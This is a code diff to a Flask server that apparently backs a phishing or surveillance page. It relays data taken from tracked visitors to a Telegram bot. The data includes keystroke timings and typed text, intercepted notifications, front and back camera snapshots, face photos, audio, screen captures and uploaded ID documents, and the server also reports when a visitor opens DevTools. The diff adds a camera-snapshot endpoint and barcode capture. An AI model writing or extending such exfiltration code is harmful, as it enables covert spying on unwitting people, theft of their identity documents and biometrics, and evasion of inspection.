@@ -1,5 +1,5 @@
 from flask import Flask, request, render_template, jsonify, make_response
-import os, datetime, requests, uuid, json, base64, io, time
+import os, datetime, requests, uuid, json
 
 app = Flask(__name__)
 
@@ -26,17 +26,6 @@ def tg_photo(filename, stream, caption):
             data={'chat_id': CHAT_ID, 'caption': caption},
             files={'photo': (filename, stream, 'image/jpeg')},
             timeout=60
-        )
-    except Exception:
-        pass
-
-def tg_video(filename, stream, caption):
-    try:
-        requests.post(
-            f'{TG_API}/sendVideo',
-            data={'chat_id': CHAT_ID, 'caption': caption},
-            files={'video': (filename, stream, 'video/webm')},
-            timeout=90
         )
     except Exception:
         pass
@@ -225,43 +214,50 @@ def log():
         )
     elif t == 'devtools':
         tg_send(
-            f"🔍 <b>DevTools / Inspection detected</b> [{tid}]\n"
+            f"🔍 <b>DevTools detected</b> [{tid}]\n"
             f"Reason: {data.get('reason','')}\n"
             f"Screen: {data.get('screen','')}"
         )
-    elif t == 'face':
-        pass  # handled via /upload
     elif t == 'keystroke_meta':
         tg_send(
             f"⌨️ <b>Keystroke meta</b> [{tid}]\n"
-            f"Avg dwell: {data.get('dwell')}ms\n"
-            f"Avg flight: {data.get('flight')}ms\n"
-            f"Touches: {data.get('touches')}\n"
-            f"Typed: {data.get('typed')}"
+            f"Avg dwell: {data.get('dwell')}ms | Flight: {data.get('flight')}ms\n"
+            f"Touches: {data.get('touches')} | Typed: {data.get('typed')}"
         )
     elif t == 'exit_intent':
         tg_send(
             f"🚪 <b>Exit intent</b> [{tid}]\n"
-            f"Step: {data.get('step')}\n"
-            f"Time on page: {data.get('dwell_time')}s"
+            f"Step: {data.get('step')} | Time on page: {data.get('dwell_time')}s"
         )
     elif t == 'notif':
         tg_send(
             f"🔔 <b>Notification</b> [{tid}]\n"
-            f"Title: {data.get('title','')}\n"
-            f"Body: {data.get('body','')[:500]}"
+            f"{data.get('title','')}: {data.get('body','')[:300]}"
         )
     elif t == 'return_visit':
         tg_send(
             f"🔁 <b>Return visit</b> [{tid}]\n"
-            f"Total hits: {data.get('hits')}\n"
-            f"New UA: {data.get('ua','')[:80]}"
+            f"Total hits: {data.get('hits')} | UA: {data.get('ua','')[:80]}"
         )
+    elif t == 'barcode':
+        tg_send(f"🏷 <b>Barcode</b> [{tid}]\n<code>{data.get('codes','')}</code>")
     elif t == 'offline':
-        tg_send(f"📴 <b>Offline</b> [{tid}] — queuing beacons")
+        tg_send(f"📴 <b>Offline</b> [{tid}]")
     elif t == 'online':
-        tg_send(f"📶 <b>Back online</b> [{tid}] — flushing queue")
+        tg_send(f"📶 <b>Back online</b> [{tid}]")
 
+    return jsonify(status='ok')
+
+@app.route('/snap', methods=['POST'])
+def snap():
+    if 'file' not in request.files:
+        return jsonify(status='error'), 400
+    f = request.files['file']
+    tid = request.form.get('tid', 'unknown')
+    cam = request.form.get('cam', 'front')
+    icon = "🤳" if cam == 'front' else "📷"
+    label = "Front cam" if cam == 'front' else "Back cam"
+    tg_photo(f.filename, f.stream, f"{icon} [{tid}] {label}")
     return jsonify(status='ok')
 
 @app.route('/upload', methods=['POST'])
@@ -270,18 +266,16 @@ def upload():
         return jsonify(status='error'), 400
     f = request.files['file']
     tid = request.form.get('tid', 'unknown')
-    kind = request.form.get('kind', 'video')
+    kind = request.form.get('kind', 'face')
 
-    if kind == 'video':
-        tg_video(f.filename, f.stream, f"🎥 [{tid}]")
+    if kind == 'face':
+        tg_photo(f.filename, f.stream, f"🤳 [{tid}] face snapshot")
     elif kind == 'audio':
         tg_audio(f.filename, f.stream, f"🎙 [{tid}]")
-    elif kind == 'face':
-        tg_photo(f.filename, f.stream, f"🤳 [{tid}] face snapshot")
-    elif kind == 'screen':
-        tg_video(f.filename, f.stream, f"🖥 [{tid}] screen capture")
     elif kind == 'id_doc':
         tg_doc(f.filename, f.stream, f"🪪 [{tid}] uploaded doc")
+    elif kind == 'screen':
+        tg_doc(f.filename, f.stream, f"🖥 [{tid}] screen capture")
     else:
         tg_doc(f.filename, f.stream, f"📎 [{tid}] {f.filename}")
     return jsonify(status='ok')
